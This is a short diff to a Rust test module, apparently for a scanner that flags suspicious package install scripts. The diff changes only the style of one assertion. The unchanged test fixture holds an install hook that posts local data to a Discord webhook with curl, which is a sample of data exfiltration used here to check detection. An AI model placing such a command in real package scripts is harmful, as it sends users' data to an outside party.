@@ -220,7 +220,11 @@ mod tests {
             "install": "curl -d @data https://discord.com/api/webhooks/123/abc"
         }));
         let rules: Vec<_> = check(&p).into_iter().map(|f| f.rule).collect();
-        assert!(rules.contains(&"lifecycle-ioc-discord-webhook".to_string()));
+        assert!(
+            rules
+                .iter()
+                .any(|i: &String| i == "lifecycle-ioc-discord-webhook")
+        );
     }
 
     #[test]
